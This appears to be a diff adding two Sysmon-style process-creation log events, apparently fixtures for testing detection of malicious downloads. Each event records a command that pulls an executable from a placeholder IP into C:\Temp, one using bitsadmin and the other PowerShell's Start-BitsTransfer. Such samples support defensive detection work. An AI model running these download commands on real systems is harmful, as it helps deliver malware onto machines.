@@ -1,0 +1,2 @@
+{"EventID": 1, "Image": "C:\\Windows\\System32\\bitsadmin.exe", "CommandLine": "bitsadmin.exe /transfer job1 /download http://203.0.113.50/payload.exe C:\\Temp\\payload.exe", "User": "CORP\\jdoe"}
+{"EventID": 1, "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe", "CommandLine": "powershell.exe -NoProfile -Command Start-BitsTransfer -Source http://198.51.100.9/a.exe -Destination C:\\Temp\\a.exe", "User": "CORP\\jdoe"}
